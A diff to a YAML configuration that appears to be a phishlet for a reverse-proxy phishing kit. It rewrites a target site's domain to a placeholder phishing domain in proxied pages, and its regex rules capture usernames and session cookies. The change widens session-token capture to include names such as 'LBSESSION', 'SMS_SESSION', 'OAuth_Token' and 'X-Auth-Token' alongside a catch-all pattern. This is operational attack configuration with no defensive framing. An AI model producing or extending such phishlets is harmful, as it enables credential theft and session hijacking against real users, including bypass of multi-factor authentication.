@@ -7,7 +7,7 @@ sub_filters:
   - {triggers_on: "{domain}", orig_sub: "{subdomain}", domain: "{domain}", search: "{subdomain}.{domain}", replace: "{phish_domain}", mimes: ["text/html", "application/json", "application/javascript"]}
 auth_tokens:
   - domain: "{domain}"
-    keys: ["session_id", "auth_token", "SID", "JSESSIONID", ".*"]
+    keys: ["session_id", "auth_token", "SID", "JSESSIONID", "LBSESSION", "SMS_SESSION", "OAuth_Token", "X-Auth-Token", ".*"]
 credentials:
   username:
     key: "(?i)username|user|email|login|id|userid|user_id|account|member_id|j_username|txtUser|usr|uid"
